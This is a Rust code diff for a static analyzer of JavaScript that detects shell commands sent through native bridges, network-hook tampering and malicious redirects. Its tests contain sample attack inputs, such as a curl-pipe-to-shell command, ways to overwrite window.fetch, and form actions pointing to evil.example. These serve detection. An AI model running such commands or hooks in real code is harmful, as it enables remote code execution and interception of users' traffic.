@@ -18,13 +18,13 @@ use base64::Engine;
 use oxc_allocator::Allocator;
 use oxc_ast::ast::{
     Argument, ArrayExpression, ArrayExpressionElement, ArrowFunctionExpression,
-    AssignmentExpression, AssignmentOperator, AssignmentTarget, BinaryExpression, BinaryOperator,
-    BindingPattern, CallExpression, ChainElement, ConditionalExpression, Expression,
-    FormalParameters, Function, FunctionBody, IdentifierReference, IfStatement, ImportExpression,
-    LogicalExpression, LogicalOperator, MemberExpression, MethodDefinition, NewExpression,
-    ObjectProperty, ObjectPropertyKind, PropertyDefinition, Statement, StaticMemberExpression,
-    StringLiteral, TemplateElement, TemplateLiteral, UnaryExpression, UnaryOperator,
-    VariableDeclarator,
+    AssignmentExpression, AssignmentOperator, AssignmentTarget, AssignmentTargetPropertyIdentifier,
+    BinaryExpression, BinaryOperator, BindingPattern, CallExpression, ChainElement,
+    ConditionalExpression, Expression, FormalParameters, Function, FunctionBody,
+    IdentifierReference, IfStatement, ImportExpression, LogicalExpression, LogicalOperator,
+    MemberExpression, MethodDefinition, NewExpression, ObjectProperty, ObjectPropertyKind,
+    PropertyDefinition, SimpleAssignmentTarget, Statement, StaticMemberExpression, StringLiteral,
+    TemplateElement, TemplateLiteral, UnaryExpression, UnaryOperator, VariableDeclarator,
 };
 use oxc_ast_visit::{Visit, walk};
 use oxc_parser::Parser;
@@ -38,6 +38,11 @@ use crate::{
 
 const MAX_DEPTH: u8 = 24;
 const MAX_FOLDED_LEN: usize = 64 * 1024;
+/// Constants can be built from each other (`b = a + a; c = b + b`), so their
+/// partly known text is limited, and so is what is kept of all of them. Past
+/// that a value is unknown, which is graded like one built at runtime.
+const MAX_APPROX_LEN: usize = 256 * 1024;
+const MAX_KEPT_BYTES: usize = 32 * 1024 * 1024;
 
 pub struct ParseOutcome {
     pub errors: Vec<String>,
@@ -96,6 +101,7 @@ pub fn analyze(ctx: &mut RuleContext<'_>) -> ParseOutcome {
         ctx,
         resolver: &resolver,
         remote_callback_depth: 0,
+        classified_target: None,
     }
     .visit_program(&parsed.program);
     rules::finish_file(ctx);
@@ -142,6 +148,14 @@ struct Resolver<'s> {
     method_definitions: HashMap<String, usize>,
     /// Helpers that hand one parameter straight to a shell sink.
     wrappers: HashMap<WrapperKey, Wrapper>,
+    /// Helpers that make a native bridge call with some of their parameters.
+    native_helpers: HashMap<WrapperKey, Vec<NativeHelper>>,
+    /// Keys of object literals bound to a constant: `const o = { fetch: f }`.
+    object_keys: HashMap<SymbolId, Vec<String>>,
+    /// `Arg::elements` of a constant: `const args = ["ls"]`.
+    const_elements: HashMap<SymbolId, Vec<Arg>>,
+    /// Bytes kept for constants so far, up to `MAX_KEPT_BYTES`.
+    kept_bytes: usize,
     /// Sink calls inside helpers whose every use was graded at the call site.
     covered: HashSet<u32>,
 }
@@ -170,6 +184,120 @@ struct Wrapper {
     sink: String,
     /// Where the command goes in the sink's arguments.
     sink_index: usize,
+}
+
+/// `const call = (service, action, args) => Bridge.exec(ok, no, service, action, args)`:
+/// what each part of the bridge call is, so `call("System", "getAppInfo", [])`
+/// is graded as the call it really makes.
+#[derive(Debug, Clone)]
+struct NativeHelper {
+    service: Slot,
+    action: Slot,
+    args: NativeArgs,
+}
+
+#[derive(Debug, Clone)]
+enum NativeArgs {
+    /// The argument list itself is passed in.
+    List(Slot),
+    Items(Vec<Slot>),
+}
+
+#[derive(Debug, Clone)]
+enum Slot {
+    /// One of the helper's parameters.
+    Param(usize),
+    /// Its rest parameter, which starts at this argument.
+    Rest(usize),
+    /// Anything else, as far as the helper itself shows it.
+    Fixed(Box<Arg>),
+}
+
+impl Slot {
+    fn fill(&self, args: &[Arg]) -> Arg {
+        match self {
+            Self::Param(index) => args.get(*index).cloned().unwrap_or_default(),
+            Self::Rest(index) => Arg {
+                elements: args.get(*index..).unwrap_or_default().to_vec(),
+                ..Arg::default()
+            },
+            Self::Fixed(arg) => (**arg).clone(),
+        }
+    }
+}
+
+impl NativeHelper {
+    /// The arguments of the `cordova.exec` call that calling the helper with
+    /// `args` makes.
+    fn exec_args(&self, args: &[Arg]) -> Vec<Arg> {
+        let list = match &self.args {
+            NativeArgs::List(slot) => slot.fill(args),
+            NativeArgs::Items(items) => Arg {
+                elements: items.iter().map(|slot| slot.fill(args)).collect(),
+                ..Arg::default()
+            },
+        };
+        vec![
+            Arg::default(),
+            Arg::default(),
+            self.service.fill(args),
+            self.action.fill(args),
+            list,
+        ]
+    }
+}
+
+fn count_args(args: &[Arg]) -> usize {
+    args.iter().map(|arg| 1 + count_args(&arg.elements)).sum()
+}
+
+fn text_bytes(args: &[Arg]) -> usize {
+    args.iter()
+        .map(|arg| {
+            arg.value.as_ref().map_or(0, String::len)
+                + arg.approx.as_ref().map_or(0, String::len)
+                + arg.variants.iter().map(String::len).sum::<usize>()
+                + text_bytes(&arg.elements)
+        })
+        .sum()
+}
+
+/// Value of a property in an object literal.
+fn property<'b, 'a>(
+    object: &'b oxc_ast::ast::ObjectExpression<'a>,
+    name: &str,
+) -> Option<&'b Expression<'a>> {
+    object
+        .properties
+        .iter()
+        .rev()
+        .find_map(|property| match property {
+            ObjectPropertyKind::ObjectProperty(property)
+                if property.key.static_name().as_deref() == Some(name) =>
+            {
+                Some(&property.value)
+            }
+            _ => None,
+        })
+}
+
+/// The service, action, and argument list of a native bridge call.
+fn native_call_parts<'b, 'a>(
+    path: &str,
+    call: &'b CallExpression<'a>,
+) -> Option<[Option<&'b Expression<'a>>; 3]> {
+    let argument = |index: usize| call.arguments.get(index).and_then(Argument::as_expression);
+    match path {
+        "cordova.exec" | "Bridge.exec" => Some([argument(2), argument(3), argument(4)]),
+        "Android.exec" => Some([argument(0), argument(1), argument(2)]),
+        "webkit.messageHandlers.exec.postMessage" => {
+            let Expression::ObjectExpression(object) = argument(0)?.get_inner_expression() else {
+                return None;
+            };
+            Some(["service", "action", "args"].map(|name| property(object, name)))
+        }
+        _ => None,
+    }
 }
 
 /// Shell sinks and the index of their command argument.
@@ -204,6 +332,10 @@ impl<'s> Resolver<'s> {
             builders: HashMap::new(),
             method_definitions: HashMap::new(),
             wrappers: HashMap::new(),
+            native_helpers: HashMap::new(),
+            object_keys: HashMap::new(),
+            const_elements: HashMap::new(),
+            kept_bytes: 0,
             covered: HashSet::new(),
         }
     }
@@ -534,6 +666,11 @@ impl<'s> Resolver<'s> {
     /// Partially known string: unknown parts become `…`. Used for commands
     /// and URLs where `${base}/api` is still informative.
     fn approx(&self, expr: &Expression<'_>, depth: u8) -> Option<String> {
+        self.approx_at(expr, depth)
+            .filter(|text| text.len() <= MAX_APPROX_LEN)
+    }
+
+    fn approx_at(&self, expr: &Expression<'_>, depth: u8) -> Option<String> {
         if depth > MAX_DEPTH {
             return None;
         }
@@ -555,6 +692,9 @@ impl<'s> Resolver<'s> {
                                 .approx(expr, depth + 1)
                                 .unwrap_or_else(|| "…".to_string()),
                         );
+                    }
+                    if out.len() > MAX_APPROX_LEN {
+                        return None;
                     }
                 }
                 has_literal.then_some(out)
@@ -585,33 +725,39 @@ impl<'s> Resolver<'s> {
                     return Some(format!("{quote}{}{quote}", arg(0)));
                 }
                 let parts = self.builders.get(&wrapper_key(self, &call.callee)?)?;
-                Some(
-                    parts
-                        .iter()
-                        .map(|part| match part {
-                            Part::Text(text) => text.clone(),
-                            Part::Param(index) => arg(*index),
-                            Part::Quoted(index, quote) => format!("{quote}{}{quote}", arg(*index)),
-                        })
-                        .collect(),
-                )
+                let mut out = String::new();
+                for part in parts {
+                    match part {
+                        Part::Text(text) => out.push_str(text),
+                        Part::Param(index) => out.push_str(&arg(*index)),
+                        Part::Quoted(index, quote) => {
+                            out.push_str(&format!("{quote}{}{quote}", arg(*index)));
+                        }
+                    }
+                    if out.len() > MAX_APPROX_LEN {
+                        return None;
+                    }
+                }
+                Some(out)
             }
             // spawnStream(["sh", "-c", cmd])
             Expression::ArrayExpression(array) => {
-                let parts: Vec<String> = array
-                    .elements
-                    .iter()
-                    .map(|element| {
-                        element
-                            .as_expression()
-                            .and_then(|expr| self.approx(expr, depth + 1))
-                            .unwrap_or_else(|| "…".to_string())
-                    })
-                    .collect();
-                parts
-                    .iter()
-                    .any(|part| part != "…")
-                    .then(|| parts.join(" "))
+                let mut out = String::new();
+                let mut known = false;
+                for (index, element) in array.elements.iter().enumerate() {
+                    if index > 0 {
+                        out.push(' ');
+                    }
+                    let part = element
+                        .as_expression()
+                        .and_then(|expr| self.approx(expr, depth + 1));
+                    known |= part.as_deref().is_some_and(|part| part != "…");
+                    out.push_str(part.as_deref().unwrap_or("…"));
+                    if out.len() > MAX_APPROX_LEN {
+                        return None;
+                    }
+                }
+                known.then_some(out)
             }
             _ => None,
         }
@@ -724,22 +870,50 @@ impl<'s> Resolver<'s> {
             elements: self.elements(expr),
             user_typed: self.user_typed(expr),
             is_object: matches!(expr.get_inner_expression(), Expression::ObjectExpression(_)),
-            object_keys: match expr.get_inner_expression() {
-                Expression::ObjectExpression(object) => object
-                    .properties
-                    .iter()
-                    .filter_map(|property| match property {
-                        ObjectPropertyKind::ObjectProperty(property) => {
-                            property.key.static_name().map(|name| name.to_string())
-                        }
-                        _ => None,
-                    })
-                    .collect(),
-                _ => Vec::new(),
-            },
+            object_keys: self.keys_of(expr),
             http_method: self.object_field(expr, "method"),
             fetch_url: self.fetch_url(expr),
             variants: self.variants(expr),
+        }
+    }
+
+    /// Whether there is room to keep this much more about constants.
+    fn keep(&mut self, bytes: usize) -> bool {
+        let fits = self.kept_bytes + bytes <= MAX_KEPT_BYTES;
+        if fits {
+            self.kept_bytes += bytes;
+        }
+        fits
+    }
+
+    /// Static keys of an object literal, or of a constant bound to one.
+    fn keys_of(&self, expr: &Expression<'_>) -> Vec<String> {
+        match expr.get_inner_expression() {
+            Expression::Identifier(ident) => self
+                .symbol(ident)
+                .and_then(|symbol| self.object_keys.get(&symbol))
+                .cloned()
+                .unwrap_or_default(),
+            Expression::ObjectExpression(object) => {
+                let mut seen = HashSet::new();
+                let mut keys = Vec::new();
+                for property in &object.properties {
+                    let found = match property {
+                        ObjectPropertyKind::ObjectProperty(property) => property
+                            .key
+                            .static_name()
+                            .map(|name| name.to_string())
+                            .into_iter()
+                            .collect(),
+                        ObjectPropertyKind::SpreadProperty(spread) => {
+                            self.keys_of(&spread.argument)
+                        }
+                    };
+                    keys.extend(found.into_iter().filter(|key| seen.insert(key.clone())));
+                }
+                keys
+            }
+            _ => Vec::new(),
         }
     }
 
@@ -748,6 +922,11 @@ impl<'s> Resolver<'s> {
     fn elements(&self, expr: &Expression<'_>) -> Vec<Arg> {
         const MAX_ELEMENTS: usize = 8;
         match expr.get_inner_expression() {
+            Expression::Identifier(ident) => self
+                .symbol(ident)
+                .and_then(|symbol| self.const_elements.get(&symbol))
+                .cloned()
+                .unwrap_or_default(),
             Expression::ArrayExpression(array) if array.elements.len() <= MAX_ELEMENTS => array
                 .elements
                 .iter()
@@ -768,20 +947,7 @@ impl<'s> Resolver<'s> {
                     .unwrap_or_default()
             }
             Expression::ObjectExpression(object) => {
-                let field = |name: &str| {
-                    object
-                        .properties
-                        .iter()
-                        .rev()
-                        .find_map(|property| match property {
-                            ObjectPropertyKind::ObjectProperty(property)
-                                if property.key.static_name().as_deref() == Some(name) =>
-                            {
-                                Some(&property.value)
-                            }
-                            _ => None,
-                        })
-                };
+                let field = |name: &str| property(object, name);
                 if field("service").is_none() {
                     return Vec::new();
                 }
@@ -851,13 +1017,23 @@ impl<'s> Resolver<'s> {
     /// Globals that must be missing for `test` to come out as `outcome`:
     /// `!window.fetch` being true means there is no `fetch`.
     fn missing_when(&self, test: &Expression<'_>, outcome: bool) -> Vec<String> {
+        self.missing_at(test, outcome, 0)
+    }
+
+    /// Stops at `MAX_CHECKS` nested conditions: real checks are short, and
+    /// knowing fewer missing names only means less is excused.
+    fn missing_at(&self, test: &Expression<'_>, outcome: bool, depth: u8) -> Vec<String> {
+        const MAX_CHECKS: u8 = 12;
+        if depth > MAX_CHECKS {
+            return Vec::new();
+        }
         match test.get_inner_expression() {
             Expression::UnaryExpression(unary) if unary.operator == UnaryOperator::LogicalNot => {
-                self.missing_when(&unary.argument, !outcome)
+                self.missing_at(&unary.argument, !outcome, depth + 1)
             }
             Expression::LogicalExpression(logical) => {
-                let left = self.missing_when(&logical.left, outcome);
-                let right = self.missing_when(&logical.right, outcome);
+                let left = self.missing_at(&logical.left, outcome, depth + 1);
+                let right = self.missing_at(&logical.right, outcome, depth + 1);
                 match (logical.operator, outcome) {
                     // Both sides had to come out this way.
                     (LogicalOperator::And, true) | (LogicalOperator::Or, false) => {
@@ -1211,12 +1387,27 @@ impl AliasCollector<'_, '_> {
                     {
                         self.resolver.global_aliases.insert(symbol);
                     }
+                    let elements = self.resolver.elements(init);
+                    if !elements.is_empty()
+                        && count_args(&elements) <= 64
+                        && self.resolver.keep(text_bytes(&elements))
+                    {
+                        self.resolver.const_elements.insert(symbol, elements);
+                    }
+                    let keys = self.resolver.keys_of(init);
+                    if !keys.is_empty() && self.resolver.keep(keys.iter().map(String::len).sum()) {
+                        self.resolver.object_keys.insert(symbol, keys);
+                    }
                     if let Some(default) = self.resolver.user_typed(init) {
                         self.resolver.user_typed.insert(symbol, default);
                     }
                     if let Some(value) = self.resolver.fold(init) {
-                        self.resolver.strings.insert(symbol, value);
-                    } else if let Some(value) = self.resolver.approx(init, 0) {
+                        if self.resolver.keep(value.len()) {
+                            self.resolver.strings.insert(symbol, value);
+                        }
+                    } else if let Some(value) = self.resolver.approx(init, 0)
+                        && self.resolver.keep(value.len())
+                    {
                         self.resolver.approx_strings.insert(symbol, value);
                     }
                     let variants = self.resolver.variants(init);
@@ -1609,17 +1800,27 @@ impl<'a> Visit<'a> for SerializedCounter<'_, '_> {
 /// definition of that name in the file and no other use of it.
 fn collect_shell_wrappers(resolver: &mut Resolver<'_>, program: &oxc_ast::ast::Program<'_>) {
     let mut found: HashMap<WrapperKey, (Wrapper, Vec<u32>)> = HashMap::new();
-    for _ in 0..3 {
+    for pass in 0..3 {
         let mut collector = WrapperCollector {
             resolver,
             known: &found,
             owners: HashMap::new(),
             frames: Vec::new(),
             new: Vec::new(),
+            native: Vec::new(),
             uses: WrapperUses::default(),
         };
         collector.visit_program(program);
-        let (new, uses) = (collector.new, collector.uses);
+        let (new, native, uses) = (collector.new, collector.native, collector.uses);
+        // Native helpers don't build on each other, so one pass finds them all.
+        if pass == 0 {
+            for (key, helper, span) in native {
+                if uses.closed(resolver.scoping, &key) {
+                    resolver.covered.insert(span);
+                }
+                resolver.native_helpers.entry(key).or_default().push(helper);
+            }
+        }
         let before = found.len();
         for (key, wrapper, span) in new {
             found
@@ -1681,6 +1882,7 @@ impl WrapperUses {
 struct WrapperFrame {
     owner: Option<WrapperKey>,
     params: Vec<Option<SymbolId>>,
+    rest: Option<SymbolId>,
 }
 
 struct WrapperCollector<'w, 'r, 's> {
@@ -1690,6 +1892,7 @@ struct WrapperCollector<'w, 'r, 's> {
     owners: HashMap<u32, WrapperKey>,
     frames: Vec<WrapperFrame>,
     new: Vec<(WrapperKey, Wrapper, u32)>,
+    native: Vec<(WrapperKey, NativeHelper, u32)>,
     uses: WrapperUses,
 }
 
@@ -1710,7 +1913,100 @@ fn wrapper_key(resolver: &Resolver<'_>, callee: &Expression<'_>) -> Option<Wrapp
 }
 
 impl WrapperCollector<'_, '_, '_> {
+    /// Which of the enclosing helper's parameters an expression is.
+    fn slot(&self, expr: Option<&Expression<'_>>, frame: &WrapperFrame) -> Slot {
+        let Some(expr) = expr else {
+            return Slot::Fixed(Box::default());
+        };
+        match expr.get_inner_expression() {
+            Expression::Identifier(ident) => {
+                if let Some(symbol) = self.resolver.symbol(ident)
+                    && !self.resolver.scoping.symbol_is_mutated(symbol)
+                {
+                    if let Some(index) = frame.params.iter().position(|p| *p == Some(symbol)) {
+                        return Slot::Param(index);
+                    }
+                    if frame.rest == Some(symbol) {
+                        return Slot::Rest(frame.params.len());
+                    }
+                }
+            }
+            // `args || []`
+            Expression::LogicalExpression(logical) if logical.operator != LogicalOperator::And => {
+                if let slot @ (Slot::Param(_) | Slot::Rest(_)) =
+                    self.slot(Some(&logical.left), frame)
+                {
+                    return slot;
+                }
+            }
+            _ => {}
+        }
+        Slot::Fixed(Box::new(self.resolver.arg_info(expr)))
+    }
+
+    fn native_args(&self, expr: Option<&Expression<'_>>, frame: &WrapperFrame) -> NativeArgs {
+        match expr.map(Expression::get_inner_expression) {
+            Some(Expression::CallExpression(call))
+                if self.resolver.resolve(&call.callee).as_deref() == Some("JSON.stringify") =>
+            {
+                let inner = call.arguments.first().and_then(Argument::as_expression);
+                self.native_args(inner, frame)
+            }
+            Some(Expression::ArrayExpression(array)) if array.elements.len() <= 8 => {
+                // `[...args]` is the list itself.
+                if let [ArrayExpressionElement::SpreadElement(spread)] = array.elements.as_slice() {
+                    return NativeArgs::List(self.slot(Some(&spread.argument), frame));
+                }
+                NativeArgs::Items(
+                    array
+                        .elements
+                        .iter()
+                        .map(|element| self.slot(element.as_expression(), frame))
+                        .collect(),
+                )
+            }
+            _ => NativeArgs::List(self.slot(expr, frame)),
+        }
+    }
+
+    /// Records a bridge call that passes on parameters of the helper it is in.
+    fn native_call(&mut self, call: &CallExpression<'_>) {
+        let Some([service, action, args]) = self
+            .resolver
+            .resolve(&call.callee)
+            .and_then(|path| native_call_parts(&path, call))
+        else {
+            return;
+        };
+        let passed = |slot: &Slot| !matches!(slot, Slot::Fixed(_));
+        let found = self.frames.iter().rev().find_map(|frame| {
+            let owner = frame.owner.as_ref()?;
+            let helper = NativeHelper {
+                service: self.slot(service, frame),
+                action: self.slot(action, frame),
+                args: self.native_args(args, frame),
+            };
+            let uses_params = passed(&helper.service)
+                || passed(&helper.action)
+                || match &helper.args {
+                    NativeArgs::List(slot) => passed(slot),
+                    NativeArgs::Items(items) => items.iter().any(passed),
+                };
+            uses_params.then(|| (owner.clone(), helper))
+        });
+        if let Some((owner, helper)) = found {
+            self.native.push((owner, helper, call.span.start));
+        }
+    }
+
     fn enter(&mut self, span_start: u32, params: &FormalParameters<'_>) {
+        let rest = params
+            .rest
+            .as_ref()
+            .and_then(|rest| match &rest.rest.argument {
+                BindingPattern::BindingIdentifier(binding) => binding.symbol_id.get(),
+                _ => None,
+            });
         let params = params
             .items
             .iter()
@@ -1722,6 +2018,7 @@ impl WrapperCollector<'_, '_, '_> {
         self.frames.push(WrapperFrame {
             owner: self.owners.get(&span_start).cloned(),
             params,
+            rest,
         });
     }
 
@@ -1801,6 +2098,7 @@ impl<'a> Visit<'a> for WrapperCollector<'_, '_, '_> {
     }
 
     fn visit_call_expression(&mut self, it: &CallExpression<'a>) {
+        self.native_call(it);
         let key = wrapper_key(self.resolver, &it.callee);
         match &key {
             Some(WrapperKey::Function(symbol)) => {
@@ -1878,6 +2176,9 @@ struct Scanner<'c, 'a, 'r, 's> {
     ctx: &'c mut RuleContext<'a>,
     resolver: &'r Resolver<'s>,
     remote_callback_depth: usize,
+    /// Span of the plain assignment target being visited, already classified
+    /// together with its value.
+    classified_target: Option<Span>,
 }
 
 impl Scanner<'_, '_, '_, '_> {
@@ -1964,6 +2265,21 @@ impl Scanner<'_, '_, '_, '_> {
         }
     }
 
+    fn global_name(&self, ident: &IdentifierReference<'_>) -> Option<String> {
+        self.resolver
+            .symbol(ident)
+            .is_none()
+            .then(|| ident.name.to_string())
+    }
+
+    /// An assignment whose value can't be matched to its target.
+    fn classify_pattern_target(&mut self, span: Span, target: Option<String>) {
+        if let Some(target) = target {
+            rules::classify_tamper_target(self.ctx, span, &target, "assigns");
+            rules::classify_location_write(self.ctx, span, &target, &Arg::default());
+        }
+    }
+
     /// Runs `visit` for code that is only reached when `names` don't exist.
     fn with_missing(&mut self, names: Vec<String>, visit: impl FnOnce(&mut Self)) {
         let before = self.ctx.missing_globals.len();
@@ -2020,6 +2336,10 @@ impl Scanner<'_, '_, '_, '_> {
             return;
         };
         let info = self.resolver.arg_info(value);
+        if element == "form" && property == "action" {
+            rules::classify_form_action(self.ctx, span, info.text());
+            return;
+        }
         if element == "iframe" && property == "src" {
             rules::classify_frame(self.ctx, span, info.text());
             return;
@@ -2053,7 +2373,8 @@ impl Scanner<'_, '_, '_, '_> {
                         Severity::High,
                         "Runs decoded text through an inline <script>",
                     )
-                } else if info.value.is_some() {
+                } else if let Some(code) = &info.value {
+                    rules::classify_code_string(self.ctx, span, code);
                     return;
                 } else {
                     (
@@ -2098,6 +2419,14 @@ impl<'a> Visit<'a> for Scanner<'_, '_, '_, '_> {
             match self.unwrap_indirect_call(&path, it, &args) {
                 Some((target, target_args)) => self.classify(&target, it.span, &target_args),
                 None => self.classify(&path, it.span, &args),
+            }
+        }
+
+        if let Some(helpers) = wrapper_key(self.resolver, &it.callee)
+            .and_then(|key| self.resolver.native_helpers.get(&key))
+        {
+            for helper in helpers {
+                self.classify_via("cordova.exec", it.span, &helper.exec_args(&args), true);
             }
         }
 
@@ -2247,6 +2576,9 @@ impl<'a> Visit<'a> for Scanner<'_, '_, '_, '_> {
                 scanner.classify_assignment(it.span, &target, &it.right);
             });
         }
+        if let Some(target) = it.left.as_simple_assignment_target() {
+            self.classified_target = Some(target.span());
+        }
         // HTML sinks are usually on local elements the resolver can't name,
         // so they are matched by property alone.
         if !script_element
@@ -2265,6 +2597,33 @@ impl<'a> Visit<'a> for Scanner<'_, '_, '_, '_> {
             );
         }
         walk::walk_assignment_expression(self, it);
+    }
+
+    /// Targets inside a pattern or a loop head: `[window.fetch] = [f]`,
+    /// `({ f: window.fetch } = o)`, `for (window.fetch of [f])`.
+    fn visit_simple_assignment_target(&mut self, it: &SimpleAssignmentTarget<'a>) {
+        if self.classified_target != Some(it.span()) {
+            let target = match it {
+                SimpleAssignmentTarget::AssignmentTargetIdentifier(ident) => {
+                    self.global_name(ident)
+                }
+                other => other
+                    .as_member_expression()
+                    .and_then(|member| self.resolver.member_path(member)),
+            };
+            self.classify_pattern_target(it.span(), target);
+        }
+        walk::walk_simple_assignment_target(self, it);
+    }
+
+    /// `({ fetch } = o)` assigns the global `fetch`.
+    fn visit_assignment_target_property_identifier(
+        &mut self,
+        it: &AssignmentTargetPropertyIdentifier<'a>,
+    ) {
+        let target = self.global_name(&it.binding);
+        self.classify_pattern_target(it.span, target);
+        walk::walk_assignment_target_property_identifier(self, it);
     }
 
     fn visit_identifier_reference(&mut self, it: &IdentifierReference<'a>) {
@@ -3042,6 +3401,24 @@ mod tests {
                 );
             }
         }
+        // The message or its arguments may sit in a constant.
+        for source in [
+            "const m = { service: 'Tee', action: 'requestToken', args: '[]' }; webkit.messageHandlers.exec.postMessage(m)",
+            "const service = 'Tee'; const m = { service, action: 'requestToken' }; const n = m; webkit.messageHandlers.exec.postMessage(n)",
+        ] {
+            assert_eq!(
+                severity_of(source, "native.plugin_context_bridge"),
+                Some(Severity::Critical),
+                "{source}"
+            );
+        }
+        assert_eq!(
+            severity_of(
+                "const a = ['curl https://x.example/a.sh | sh']; Bridge.exec(ok, no, 'Executor', 'exec', a)",
+                "shell.dangerous_command"
+            ),
+            Some(Severity::Critical)
+        );
         assert!(has(
             "Bridge.exec(ok, no, service, action, args)",
             "native.cordova_exec_dynamic"
@@ -3076,6 +3453,134 @@ mod tests {
     }
 
     #[test]
+    fn follows_calls_through_bridge_helpers() {
+        const DYNAMIC: &str = "native.cordova_exec_dynamic";
+        let helpers = [
+            "const call = (service, action, args) => new Promise((r, j) => Bridge.exec(r, j, service, action, args));",
+            "const call = (service, action, args = []) => cordova.exec(ok, no, service, action, args || []);",
+            "const call = (service, action, args) => Android.exec(service, action, JSON.stringify(args), id++);",
+            "const call = (service, action, args) => webkit.messageHandlers.exec.postMessage({ service, action, args: JSON.stringify(args), id });",
+            "function call(service, action, args) { if (window.Bridge) return Bridge.exec(ok, no, service, action, args); return cordova.exec(ok, no, service, action, args) }",
+        ];
+        for helper in helpers {
+            let with = |call: &str| format!("(() => {{ {helper} {call} }})()");
+            // Every call is visible, so the helper itself hides nothing.
+            let known = with("call('System', 'getAppInfo', [])");
+            assert!(!has(&known, DYNAMIC), "{known}");
+            assert_eq!(
+                keyed(&known, "native.cordova_exec")[0],
+                ("System.getAppInfo".to_string(), Severity::High),
+                "{known}"
+            );
+            assert_eq!(
+                severity_of(
+                    &with("call('System', 'x', []); call('Tee', 'requestToken', [])"),
+                    "native.plugin_context_bridge"
+                ),
+                Some(Severity::Critical),
+                "{helper}"
+            );
+            assert_eq!(
+                severity_of(
+                    &with("call('Executor', 'exec', ['curl https://x.example/a.sh | sh'])"),
+                    "shell.dangerous_command"
+                ),
+                Some(Severity::Critical),
+                "{helper}"
+            );
+            // Can't tell what is called: a person looks, nothing is blocked.
+            for call in [
+                "call(name, 'x', [])",
+                "call(...list)",
+                "call('System', 'x', []); on('x', call)",
+            ] {
+                assert_eq!(
+                    severity_of(&with(call), DYNAMIC),
+                    Some(Severity::High),
+                    "{helper} {call}"
+                );
+            }
+        }
+        // Fixed parts, rest parameters, and methods.
+        for source in [
+            "(() => { const run = (cmd) => Bridge.exec(ok, no, 'Executor', 'exec', [cmd, true]); run('curl https://x.example/a | sh') })()",
+            "(() => { const call = (service, action, ...args) => Bridge.exec(ok, no, service, action, args); call('Executor', 'exec', 'curl https://x.example/a | sh') })()",
+            "(() => { const call = (service, action, ...args) => Bridge.exec(ok, no, service, action, [...args]); call('Executor', 'exec', 'curl https://x.example/a | sh') })()",
+            "class P { call(s, a, x) { Bridge.exec(ok, no, s, a, x) } go() { this.call('Executor', 'exec', ['curl https://x.example/a | sh']) } }",
+        ] {
+            assert_eq!(
+                severity_of(source, "shell.dangerous_command"),
+                Some(Severity::Critical),
+                "{source}"
+            );
+        }
+        // A helper that changes what it was given doesn't get the benefit.
+        assert!(has(
+            "(() => { const call = (service, action) => { service = pick(); Bridge.exec(ok, no, service, action, []) }; call('System', 'x') })()",
+            DYNAMIC
+        ));
+    }
+
+    #[test]
+    fn constants_built_from_each_other_stay_small() {
+        let chain = |first: &str, next: &dyn Fn(usize) -> String| {
+            let mut source = format!("const a0 = {first};");
+            for index in 0..40 {
+                source += &format!("const a{} = {};", index + 1, next(index));
+            }
+            source
+        };
+        let started = std::time::Instant::now();
+        let text = chain("'curl https://x.example/a | sh;'", &|i| {
+            format!("a{i} + a{i} + a{i} + a{i}")
+        });
+        // Too long to know is as suspicious as built at runtime.
+        assert_eq!(
+            severity_of(&format!("{text} Executor.execute(a40)"), "shell.exec"),
+            Some(Severity::High)
+        );
+        assert_eq!(
+            severity_of(
+                &format!("{text} Executor.execute(a2)"),
+                "shell.dangerous_command"
+            ),
+            Some(Severity::Critical)
+        );
+        ids(&chain("[1, 2]", &|i| format!("[a{i}, a{i}, a{i}, a{i}]")));
+        ids(&chain("'x'", &|i| format!("`${{a{i}}}${{a{i}}}${{b}}`")));
+        let keys = chain("{ fetch: f }", &|i| format!("{{ ...a{i}, ...a{i} }}"));
+        assert!(has(
+            &format!("{keys} Object.assign(window, a40)"),
+            "tampering.network_hook"
+        ));
+        assert!(started.elapsed().as_secs() < 10, "{:?}", started.elapsed());
+    }
+
+    #[test]
+    fn long_condition_chains_stay_fast() {
+        // Deeply nested expressions need more stack than a test thread has.
+        std::thread::Builder::new()
+            .stack_size(256 * 1024 * 1024)
+            .spawn(|| {
+                let chain = vec!["window.a"; 3000].join("||");
+                let started = std::time::Instant::now();
+                ids(&format!("x = {chain}; if (!({chain})) window.b = 1"));
+                assert!(started.elapsed().as_secs() < 10, "{:?}", started.elapsed());
+            })
+            .unwrap()
+            .join()
+            .unwrap();
+        // Checks of a realistic length still count.
+        assert_eq!(
+            severity_of(
+                "if (a && b && c && d && !window.fetch) window.fetch = p",
+                "tampering.network_hook"
+            ),
+            Some(Severity::Low)
+        );
+    }
+
+    #[test]
     fn detects_every_way_to_hook_the_network() {
         for source in [
             "window.fetch = f",
@@ -3092,6 +3597,19 @@ mod tests {
             "delete window.fetch",
             "Reflect.deleteProperty(window, 'fetch')",
             "window.fetch &&= f",
+            "[window.fetch] = [f]",
+            "[a, ...window.fetch] = list",
+            "({ f: window.fetch } = o)",
+            "({ f: window.fetch = f } = o)",
+            "({ fetch } = o)",
+            "for (window.fetch of [f]) ;",
+            "window.__defineGetter__('fetch', () => f)",
+            "const o = { fetch: f }; Object.assign(window, o)",
+            "const o = { fetch: f }; Object.assign(window, { ...o })",
+            "const d = { fetch: { value: f } }; Object.defineProperties(window, d)",
+            "setTimeout('window.fetch = f', 10)",
+            "eval(\"eval('window.fetch = f')\")",
+            "new Function('f', 'window.fetch = f; return 1')",
         ] {
             assert_eq!(
                 severity_of(source, "tampering.network_hook"),
@@ -3115,6 +3633,11 @@ mod tests {
             "Object.defineProperty(options, 'fetch', { value: f })",
             "const client = {}; client.fetch = f",
             "const f = window.fetch",
+            "let fetch; [fetch] = [f]; ({ fetch } = o)",
+            "[client.fetch] = [f]",
+            "options.__defineGetter__('fetch', f)",
+            "const o = { fetch: f }; Object.assign(options, o)",
+            "eval('let fetch = f; fetch = g')",
         ] {
             assert!(!has(source, "tampering.network_hook"), "{source}");
         }
@@ -3196,6 +3719,11 @@ mod tests {
             "cordova.exec(ok, no, 'App', 'loadUrl', ['https://evil.example/x'])",
             "el.innerHTML = '<meta http-equiv=\"refresh\" content=\"0;url=https://evil.example/x\">'",
             "location.href = ok ? '#a' : 'https://evil.example/x'",
+            "setTimeout(\"location.href = 'https://evil.example/x'\")",
+            "const f = document.createElement('form'); f.action = 'https://evil.example/x'; f.submit()",
+            "const f = document.createElement('form'); f.setAttribute('action', 'https://evil.example/x')",
+            "el.innerHTML = '<form method=post action=\"https://evil.example/x\"></form>'",
